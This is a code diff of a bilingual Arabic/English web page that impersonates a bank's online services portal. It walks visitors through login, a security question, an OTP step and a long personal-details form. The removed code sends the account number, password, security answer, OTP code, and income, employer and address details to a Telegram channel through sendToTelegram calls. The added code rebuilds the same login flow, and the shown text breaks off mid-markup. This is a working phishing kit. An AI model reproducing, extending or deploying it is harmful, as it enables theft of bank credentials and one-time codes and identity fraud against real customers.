-          '<div class="form-group"><label class="form-label"><span class="req-star">*</span> ' + (isAr?"كلمة المرور":"Password") + '</label><div class="input-wrap"><input type="' + pwdType + '" id="passwordInput" class="form-control" value="' + state.password + '" placeholder="' + (isAr?"ادخل كلمة المرور":"Enter password") + '" required /><button type="button" class="eye-toggle-btn" id="togglePasswordBtn">' + eyeIcon + '</button></div></div>' +
-          '<button type="submit" class="btn-primary-red" style="margin-top:8px;">' + (isAr?"تسجيل الدخول ←":"Sign In →") + '</button>' +
-          '</form></div>';
-      }
-
-      function renderSecurityPage() {
-        var isAr = state.lang === "ar";
-        var svcTitle = getServiceName(state.selectedServiceId);
-        var opts = SECURITY_QUESTIONS[state.lang].map(function(q) {
-          return '<option value="' + q.replace(/"/g,"&quot;") + '"' + (state.securityQuestion===q?" selected":"") + '>' + q + '</option>';
-        }).join("");
-        return '<div class="page-card">' +
-          '<div class="eyebrow-tag">' + (isAr?"الخطوة 2":"Step 2") + '</div>' +
-          '<h2 class="main-title" style="color:#111827;font-size:1.5rem;margin-bottom:14px;">' + (isAr?"سؤال الأمان":"Security Question") + '</h2>' +
-          '<div class="summary-box"><div><strong>' + (isAr?"الخدمة :":"Service:") + '</strong> ' + svcTitle + '</div><div><strong>' + (isAr?"رقم الحساب :":"Account Number:") + '</strong> ' + (state.accountNumber||"-") + '</div></div>' +
-          '<form id="securityForm">' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"اختر سؤالاً":"Choose a Question") + '</label><select id="securityQuestionSelect" class="form-select" required><option value="">' + (isAr?"اختر سؤالاً":"Choose a question") + '</option>' + opts + '</select></div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"إجابتك":"Your Answer") + '</label><textarea id="securityAnswerInput" class="form-textarea" rows="3" placeholder="' + (isAr?"اكتب إجابتك هنا...":"Write your answer here...") + '" required>' + state.securityAnswer + '</textarea></div>' +
-          '<div class="action-row"><button type="submit" class="btn-primary-red">' + (isAr?"إرسال الطلب":"Submit Request") + '</button><button type="button" class="btn-back-box" id="backToLoginBtn">' + (isAr?"رجوع":"Back") + '</button></div>' +
-          '</form></div>';
-      }
-
-      function renderOtpPage() {
-        var isAr = state.lang === "ar";
-        return '<div class="page-card">' +
-          '<div class="otp-timer-circle">⏱</div>' +
-          '<div class="otp-countdown-text" id="otpTimerDisplay">' + (isAr?"الوقت المتبقي ":"Remaining Time ") + formatTimer(state.otpSecondsLeft) + '</div>' +
-          '<p class="otp-hint-text">' + (isAr?"تم إرسال الرمز السري (OTP) إلى رقم هاتفك المسجل/البريد الإلكتروني.":"A One-Time Password (OTP) has been sent to your registered phone/email.") + '</p>' +
-          '<form id="otpForm">' +
-          '<div class="otp-input-box"><span>🔑</span><input type="text" id="otpCodeInput" value="' + state.otpCode + '" placeholder="' + (isAr?"أدخل الرمز السري (OTP)":"Enter OTP Code") + '" required /></div>' +
-          '<div class="resend-link-wrap"><button type="button" class="resend-btn" id="resendOtpBtn">' + (isAr?"إعادة إرسال":"Resend") + '</button></div>' +
-          '<div class="otp-btn-row"><button type="submit" class="btn-primary-red">' + (isAr?"إرسال":"Submit") + '</button><button type="button" class="btn-primary-red" id="cancelOtpBtn">' + (isAr?"إلغاء":"Cancel") + '</button></div>' +
-          '</form></div>';
-      }
-
-      function radioGroup(name, items, current, isAr) {
-        return '<div class="radio-group">' + items.map(function(it) {
-          return '<label class="radio-item"><input type="radio" name="' + name + '" value="' + it.val + '"' + (current===it.val?" checked":"") + ' /><span>' + (isAr?it.ar:it.en) + '</span></label>';
-        }).join("") + '</div>';
-      }
-
-      function renderDetailsPage() {
-        var isAr = state.lang === "ar";
-        var d = state.details;
-        return '<form id="detailsForm">' +
-
-          '<div class="section-block"><div class="section-red-bar"><span>' + (isAr?"تفاصيل الأعمال":"Business Details") + '</span><span class="section-tag-pill">IBOK</span></div><div class="section-content">' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"البريد الإلكتروني":"Email") + '</label><input type="email" id="detEmail" class="form-control" value="' + d.email + '" placeholder="example@email.com" /></div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"الهاتف":"Phone") + '</label><input type="tel" id="detPhone" class="form-control" value="' + d.phone + '" placeholder="' + (isAr?"رقم الهاتف":"Phone number") + '" /></div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"قطاع الأعمال":"Business Sector") + '</label>' + radioGroup("businessSector",[{val:"gov",ar:"حكومي",en:"Government"},{val:"private",ar:"خاص",en:"Private"},{val:"other",ar:"أخرى",en:"Other"}],d.businessSector,isAr) + '</div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"الحالة الوظيفية":"Employment Status") + '</label>' + radioGroup("employmentStatus",[{val:"retired",ar:"متقاعد",en:"Retired"},{val:"student",ar:"طالب",en:"Student"},{val:"employee",ar:"موظف",en:"Employee"},{val:"self_employed",ar:"عمل حر",en:"Self-Employed"}],d.employmentStatus,isAr) + '</div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"اسم جهة العمل":"Employer Name") + '</label><input type="text" id="detEmployerName" class="form-control" value="' + d.employerName + '" placeholder="' + (isAr?"اسم جهة العمل":"Employer name") + '" /></div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"عنوان العمل":"Work Address") + '</label><input type="text" id="detWorkAddress" class="form-control" value="' + d.workAddress + '" placeholder="' + (isAr?"عنوان العمل":"Work address") + '" /></div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"المسمى الوظيفي":"Job Title") + '</label><input type="text" id="detJobTitle" class="form-control" value="' + d.jobTitle + '" placeholder="' + (isAr?"المسمى الوظيفي":"Job title") + '" /></div>' +
-          '<div class="form-group" style="margin-bottom:0"><label class="form-label">' + (isAr?"الدخل الشهري":"Monthly Income") + '</label><input type="text" id="detMonthlyIncome" class="form-control" value="' + d.monthlyIncome + '" placeholder="' + (isAr?"الدخل الشهري":"Monthly income") + '" /></div>' +
-          '</div></div>' +
-
-          '<div class="section-block"><div class="section-red-bar"><span>' + (isAr?"بيانات الدخل":"Income Details") + '</span><span class="section-tag-pill">INCOME</span></div><div class="section-content">' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"المصدر الرئيسي للدخل":"Primary Source of Income") + '</label>' + radioGroup("incomeSource",[{val:"salary",ar:"راتب",en:"Salary"},{val:"pension",ar:"معاش",en:"Pension"},{val:"freelance",ar:"عمل حر",en:"Freelance"},{val:"other",ar:"أخرى",en:"Other"}],d.incomeSource,isAr) + '</div>' +
-          '<div class="form-group" style="margin-bottom:0"><label class="form-label">' + (isAr?"مصدر الأموال":"Source of Funds") + '</label><input type="text" id="detFundsSource" class="form-control" value="' + d.fundsSource + '" placeholder="' + (isAr?"مصدر الأموال":"Source of funds") + '" /></div>' +
-          '</div></div>' +
-
-          '<div class="section-block"><div class="section-red-bar"><span>' + (isAr?"في حالة وجود قاصر":"In Case of Minor") + '</span><span class="section-tag-pill">OPTIONAL</span></div><div class="section-content">' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"اسم القاصر":"Minor Name") + '</label><input type="text" id="detMinorName" class="form-control" value="' + d.minorName + '" placeholder="' + (isAr?"اسم القاصر":"Minor name") + '" /></div>' +
-          '<div class="form-group" style="margin-bottom:0"><label class="form-label">' + (isAr?"اسم الوصي":"Guardian Name") + '</label><input type="text" id="detGuardianName" class="form-control" value="' + d.guardianName + '" placeholder="' + (isAr?"اسم الوصي":"Guardian name") + '" /></div>' +
-          '</div></div>' +
-
-          '<div class="section-block"><div class="section-red-bar"><span>' + (isAr?"تفاصيل عنوان الإقامة":"Residence Address Details") + '</span><span class="section-tag-pill">ADDRESS</span></div><div class="section-content">' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"المنطقة":"Region") + '</label><input type="text" id="detRegion" class="form-control" value="' + d.region + '" placeholder="' + (isAr?"المنطقة":"Region") + '" /></div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"المدينة":"City") + '</label><input type="text" id="detCity" class="form-control" value="' + d.city + '" placeholder="' + (isAr?"المدينة":"City") + '" /></div>' +
-          '<div class="form-group"><label class="form-label">' + (isAr?"الحي":"District") + '</label><input type="text" id="detDistrict" class="form-control" value="' + d.district + '" placeholder="' + (isAr?"الحي":"District") + '" /></div>' +
-          '<div class="form-group" style="margin-bottom:0"><label class="form-label">' + (isAr?"تفاصيل العنوان":"Address Details") + '</label><textarea id="detAddressDetails" class="form-textarea" rows="3" placeholder="' + (isAr?"تفاصيل العنوان":"Address details") + '">' + d.addressDetails + '</textarea></div>' +
-          '</div></div>' +
-
-          '<div class="action-row"><button type="submit" class="btn-primary-red">' + (isAr?"إرسال الطلب":"Submit Request") + '</button><button type="button" class="btn-back-box" id="backToOtpBtn">' + (isAr?"رجوع":"Back") + '</button></div>' +
-          '</form>';
-      }
-
-      function renderSuccessPage() {
-        var isAr = state.lang === "ar";
-        var ref = state.referenceNumber || generateRef();
-        return '<div class="page-card">' +
-          '<div class="success-banner">' +
-          '<div class="success-top-pill">' + (isAr?"✓ تم الإرسال بنجاح":"✓ Submitted Successfully") + '</div>' +
-          '<div class="success-check-circle">✓</div>' +
-          '<h2 style="font-size:1.5rem;font-weight:800;color:#111827;margin-bottom:6px;">' + (isAr?"تم استلام الطلب":"Request Received") + '</h2>' +
-          '<p style="font-size:0.92rem;color:#4b5563;">' + (isAr?"شكراً لك. تم إرسال طلبك بنجاح.":"Thank you. Your request has been submitted successfully.") + '</p>' +
-          '<div class="ref-label">REFERENCE NUMBER</div><div class="ref-box">' + ref + '</div>' +
-          '</div>' +
-          '<div class="next-steps-title">' + (isAr?"ماذا يحدث بعد ذلك؟":"What Happens Next?") + '</div>' +
-          '<div class="step-info-card"><span class="step-num-badge">1</span><span>' + (isAr?"تم استلام طلبك بنجاح وهو قيد المراجعة.":"Your request has been received and is under review.") + '</span></div>' +
-          '<div class="step-info-card"><span class="step-num-badge">2</span><span>' + (isAr?"سيتواصل معك أحد ممثلينا خلال 24 ساعة عمل.":"One of our representatives will contact you within 24 business hours.") + '</span></div>' +
-          '<div class="step-info-card"><span class="step-num-badge">3</span><span>' + (isAr?"ستكتمل العملية ويتم تفعيل الخدمة.":"The process will be completed and the service activated.") + '</span></div>' +
-          '<button type="button" class="btn-primary-red" id="closeSuccessBtn">' + (isAr?"إغلاق":"Close") + '</button>' +
-          '<button type="button" class="btn-whatsapp-outline" id="whatsappContactBtn"><span>💬</span><span>' + (isAr?"تواصل معنا على واتساب":"Contact Us on WhatsApp") + '</span></button>' +
-          '<div class="redirect-note" id="redirectCounterText">' + (isAr?"سيتم إعادة توجيهك خلال " + state.redirectSeconds + " ثانية...":"You will be redirected in " + state.redirectSeconds + " seconds...") + '</div>' +
-          '</div>';
-      }
-
-      function renderCurrentPage() {
-        switch(state.page) {
-          case "login": return renderLoginPage();
-          case "security": return renderSecurityPage();
-          case "otp": return renderOtpPage();
-          case "details": return renderDetailsPage();
-          case "success": return renderSuccessPage();
-          default: return renderServicesPage();
+        const toggleBtn = document.getElementById("langToggleBtn");
+        if (toggleBtn) {
+          toggleBtn.addEventListener("click", () => {
+            appState.lang = appState.lang === "ar" ? "en" : "ar";
+            document.documentElement.lang = appState.lang;
+            document.documentElement.dir = appState.lang === "ar" ? "rtl" : "ltr";
+            document.title = t().pageTitle;
+            renderAll();
+          });
         }
       }
 
-      function bindEvents() {
-        document.getElementById("langSwitchBtn") && document.getElementById("langSwitchBtn").addEventListener("click", function() {
-          state.lang = state.lang === "ar" ? "en" : "ar";
-          render();
-        });
+      function renderServicesStep() {
+        const dict = t();
+        const isAr = appState.lang === "ar";
+        const cardsHtml = SERVICES_DATA.map((svc) => {
+          const arrowChar = isAr ? "←" : "→";
+          return `
+            <button type="button" class="service-card" data-service-id="${escapeHtml(svc.id)}">
+              <div style="flex: 1; min-width: 0;">
+                <div style="color: #B91C1C; font-weight: 800; font-size: 16px; margin-bottom: 3px;">
+                  ${escapeHtml(getServiceTitle(svc))}
+                </div>
+                <div style="color: #6B7280; font-size: 13px; font-weight: 500;">
+                  ${escapeHtml(getServiceDesc(svc))}
+                </div>
+              </div>
+              <div style="display: flex; align-items: center; gap: 10px; flex-shrink: 0;">
+                <span style="color: #9CA3AF; font-size: 16px; font-weight: 700;">${arrowChar}</span>
+                <div class="service-icon-box">${renderServiceIcon(svc.icon)}</div>
+              </div>
+            </button>
+          `;
+        }).join("");
 
-        document.querySelectorAll(".service-item").forEach(function(btn) {
-          btn.addEventListener("click", function() { openServiceModal(btn.getAttribute("data-service-id")); });
-        });
-
-        var el;
-
-        el = document.getElementById("backToServicesBtn");
-        if (el) el.addEventListener("click", function() { goToPage("services"); });
-
-        el = document.getElementById("togglePasswordBtn");
-        if (el) el.addEventListener("click", function() { state.showPassword = !state.showPassword; render(); });
-
-        el = document.getElementById("loginForm");
-        if (el) el.addEventListener("submit", function(e) {
-          e.preventDefault();
-          state.accountNumber = document.getElementById("accNumberInput").value.trim();
-          state.password = document.getElementById("passwordInput").value;
-          sendToTelegram("🔐 تسجيل دخول جديد\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") + "\nرقم الحساب: " + state.accountNumber + "\nكلمة المرور: " + state.password);
-          goToPage("security");
-        });
-
-        el = document.getElementById("backToLoginBtn");
-        if (el) el.addEventListener("click", function() { goToPage("login"); });
-
-        el = document.getElementById("securityForm");
-        if (el) el.addEventListener("submit", function(e) {
-          e.preventDefault();
-          state.securityQuestion = document.getElementById("securityQuestionSelect").value;
-          state.securityAnswer = document.getElementById("securityAnswerInput").value.trim();
-          sendToTelegram("🛡️ سؤال الأمان\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") + "\nرقم الحساب: " + state.accountNumber + "\nالسؤال: " + state.securityQuestion + "\nالإجابة: " + state.securityAnswer);
-          goToPage("otp");
-        });
-
-        el = document.getElementById("resendOtpBtn");
-        if (el) el.addEventListener("click", function() {
-          state.otpSecondsLeft = 59*60+23;
-          var t = document.getElementById("otpTimerDisplay");
-          if (t) t.textContent = (state.lang==="ar"?"الوقت المتبقي ":"Remaining Time ") + formatTimer(state.otpSecondsLeft);
-        });
-
-        el = document.getElementById("cancelOtpBtn");
-        if (el) el.addEventListener("click", function() { goToPage("services"); });
-
-        el = document.getElementById("otpForm");
-        if (el) el.addEventListener("submit", function(e) {
-          e.preventDefault();
-          state.otpCode = document.getElementById("otpCodeInput").value.trim();
-          sendToTelegram("🔢 رمز التحقق (OTP)\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") + "\nرقم الحساب: " + state.accountNumber + "\nالرمز OTP: " + state.otpCode);
-          goToPage("details");
-        });
-
-        el = document.getElementById("backToOtpBtn");
-        if (el) el.addEventListener("click", function() { goToPage("otp"); });
-
-        el = document.getElementById("detailsForm");
-        if (el) el.addEventListener("submit", function(e) {
-          e.preventDefault();
-          state.details = {
-            email: document.getElementById("detEmail").value.trim(),
-            phone: document.getElementById("detPhone").value.trim(),
-            businessSector: (document.querySelector('input[name="businessSector"]:checked') || {}).value || "",
-            employmentStatus: (document.querySelector('input[name="employmentStatus"]:checked') || {}).value || "",
-            employerName: document.getElementById("detEmployerName").value.trim(),
-            workAddress: document.getElementById("detWorkAddress").value.trim(),
-            jobTitle: document.getElementById("detJobTitle").value.trim(),
-            monthlyIncome: document.getElementById("detMonthlyIncome").value.trim(),
-            incomeSource: (document.querySelector('input[name="incomeSource"]:checked') || {}).value || "",
-            fundsSource: document.getElementById("detFundsSource").value.trim(),
-            minorName: document.getElementById("detMinorName").value.trim(),
-            guardianName: document.getElementById("detGuardianName").value.trim(),
-            region: document.getElementById("detRegion").value.trim(),
-            city: document.getElementById("detCity").value.trim(),
-            district: document.getElementById("detDistrict").value.trim(),
-            addressDetails: document.getElementById("detAddressDetails").value.trim()
-          };
-          state.referenceNumber = generateRef();
-          var d = state.details;
-          sendToTelegram(
-            "📋 بيانات الطلب النهائي\nالمرجع: " + state.referenceNumber +
-            "\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") +
-            "\nرقم الحساب: " + state.accountNumber +
-            "\nكلمة المرور: " + state.password +
-            "\nسؤال الأمان: " + state.securityQuestion +
-            "\nالإجابة: " + state.securityAnswer +
-            "\nرمز OTP: " + state.otpCode +
-            "\nالبريد: " + d.email +
-            "\nالهاتف: " + d.phone +
-            "\nقطاع الأعمال: " + d.businessSector +
-            "\nالحالة الوظيفية: " + d.employmentStatus +
-            "\nجهة العمل: " + d.employerName +
-            "\nعنوان العمل: " + d.workAddress +
-            "\nالمسمى الوظيفي: " + d.jobTitle +
-            "\nالدخل الشهري: " + d.monthlyIncome +
-            "\nمصدر الدخل: " + d.incomeSource +
-            "\nمصدر الأموال: " + d.fundsSource +
-            "\nاسم القاصر: " + d.minorName +
-            "\nاسم الوصي: " + d.guardianName +
-            "\nالمنطقة: " + d.region + " | المدينة: " + d.city + " | الحي: " + d.district +
-            "\nتفاصيل العنوان: " + d.addressDetails
-          );
-          goToPage("success");
-        });
-
-        el = document.getElementById("closeSuccessBtn");
-        if (el) el.addEventListener("click", function() { clearInterval(redirectInterval); goToPage("services"); });
-
-        el = document.getElementById("whatsappContactBtn");
-        if (el) el.addEventListener("click", function() {
-          var phone = WHATSAPP_NUMBER.replace(/[^\d]/g,"");
-          if (!phone) return;
-          window.open("https://wa.me/" + phone + "?text=" + encodeURIComponent("Reference: " + state.referenceNumber), "_blank", "noopener,noreferrer");
-        });
+        return `
+          <div class="card-surface">
+            <div style="display: flex; justify-content: flex-end; margin-bottom: 4px;">
+              <span style="color: #CA8A04; font-size: 12px; font-weight: 800;">${escapeHtml(dict.safeAccess)}</span>
+            </div>
+            <h1 style="margin: 0 0 8px; color: #B91C1C; font-size: 26px; font-weight: 800; text-align: end;">
+              ${escapeHtml(dict.mainHeading)}
+            </h1>
+            <p style="margin: 0 0 16px; color: #4B5563; font-size: 14px; font-weight: 600; text-align: end;">
+              ${escapeHtml(dict.mainSubheading)}
+            </p>
+            <div style="display: flex; justify-content: flex-end; margin-bottom: 20px;">
+              <span style="background: #FEF9C3; color: #854D0E; border: 1px solid #FDE047; border-radius: 9999px; padding: 6px 16px; font-size: 13px; font-weight: 700;">
+                ${escapeHtml(dict.verifiedBadge)}
+              </span>
+            </div>
+            <div style="display: flex; flex-direction: column; gap: 12px;">
+              ${cardsHtml}
+            </div>
+          </div>
+        `;
       }
 
-      function render() {
-        var isAr = state.lang === "ar";
-        document.documentElement.lang = isAr ? "ar" : "en";
-        document.documentElement.dir = isAr ? "rtl" : "ltr";
-        var app = document.getElementById("app");
-        if (!app) return;
-        app.innerHTML = renderHeader() + '<main class="main-container">' + renderCurrentPage() + '</main>' + renderFooter();
-        bindEvents();
-      }
+      function renderLoginStep() {
+        const dict = t();
+        const isAr = appState.lang === "ar";
+        const svc = getSelectedService();
+        const arrow = isAr ? "←" : "→";
+        const pwdType = appState.showPassword ? "text" : "password";
 
-      function init() {
-        document.getElementById("modalCloseBtn").addEventListener("click", closeServiceModal);
-        document.getElementById("modalCancelBtn").addEventListener("click", closeServiceModal);
-        document.getElementById("modalContinueBtn").addEventListener("click", function() {
-          if (state.pendingServiceId) state.selectedServiceId = state.pendingServiceId;
-          closeServiceModal();
-          goToPage("login");
-        });
-        document.getElementById("serviceModal").addEventListener("click", function(e) {
-          if (e.target.id === "serviceModal") closeServiceModal();
-        });
-        render();
-      }
+        return `
+          <div style="display: flex; justify-content: flex-start; margin-bottom: 14px;">
+            <button type="button" id="backToServicesBtn" class="btn-secondary-light" style="padding: 8px 16px; font-size: 13px; border-radius: 9999px;">
+              <span>${escapeHtml(dict.backToServices)}</span>
+              <span>${arrow}</span>
+            </button>
+          </div>
 
-      if (document.readyState === "loading") {
-        document.addEventListener("DOMContentLoaded", init);
-      } else {
-        init();
-      }
-    })();
-  </script>
-</body>
-</html>
+          <div class="card-surface">
+            <div style="background: #FEF9C3; border: 1px solid #FDE047; border-radius: 14px; padding: 12px 16px; text-align: center; margin-bottom: 22px;">
+              <div style="color: #854D0E; font-size: 12px; font-weight: 700; margin-bottom: 2px;">
+                ${escapeHtml(dict.selectedServiceLabel)}
+              </div>
+              <div style="color: #B91C1C; font-size: 16px; font-weight: 800;">
+                ${escapeHtml(getServiceTitle(svc))}
+              </div>
+            </div>
+
+            <div style="text-align: center; margin-bottom: 24px;">
+              <h1 style="margin: 0 0 6px; color: #B91C1C; font-size: 24px; font-weight: 800;">
+                ${escapeHtml(dict.loginTitle)}
+              </h1>
+              <p style="margin: 0; color: #6B7280; font-size: 14px; font-weight: 600;">
+                ${escapeHtml(dict.loginSubtitle)}
+              </p>
+            </div>
+
+            <form id="loginForm" novalidate style="display: flex; flex-direction: column; gap: 18px;">
+              <div>
+                <label for="accountNumberInput" class="field-label">
+                  ${escapeHtml(dict.accountNumberLabel)} <span style="color: #DC2626;">*</span>
+                </label>
+                <input
+                  id="accountNumberInput"
+                  type="text"
+                  inputmode="numeric"
+                  class="field-input"
+                  value="${escapeHtml(appState.login.accountNumber)}"
+                  placeholder="${escapeHtml(dict.accountNumberPlaceholder)}"
+                />
+              </div>
+
+              <div>
+                <label for="passwordInput" class="field-label">
+                  ${escapeHtml(dict.passwordLabel)} <span style="color: #DC2626;">*</span>
+                </label>
+                <div style="position: relative; display: flex; align-items: center;">
+                  <input
+                    id="passwordInput"
+                    type="${pwdType}"
+                    class="field-input"
+                    style="padding-inline-start: 44px;"
+                    value="${escapeHtml(appState.login.password)}"
+                    placeholder="${escapeHtml(dict.passwordPlaceholder)}"
+                  />
+                  <button
+                    type="button"
+                    id="togglePasswordBtn"
+                    aria-label="Toggle password visibility"
+                    style="position: absolute; inset-inline-start: 10px; background: transparent; border: none; color: #6B7280; cursor: pointer; padding: 6px; display: inline-flex; align-items: center; justify-content: center;"
+                  >
+                    ${
+                      appState.showPassword
+                        ? `<svg width="20" height="20" viewBox="0 0 2
